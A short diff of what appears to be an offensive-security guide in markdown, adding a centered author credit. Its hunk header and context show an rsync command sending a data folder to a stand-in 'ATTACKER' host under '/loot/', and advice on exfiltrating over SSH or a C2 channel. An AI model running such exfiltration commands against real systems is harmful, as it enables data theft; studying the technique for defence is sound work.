@@ -108,3 +108,11 @@ rsync -avz -e ssh ./data user@ATTACKER:/loot/
 
 > Prefer transferring over an authenticated channel you already have (SSH, your C2),
 > and verify hashes on both ends.
+
+---
+
+<div align="center">
+
+**Author / Gresa Hisa**
+
+</div>
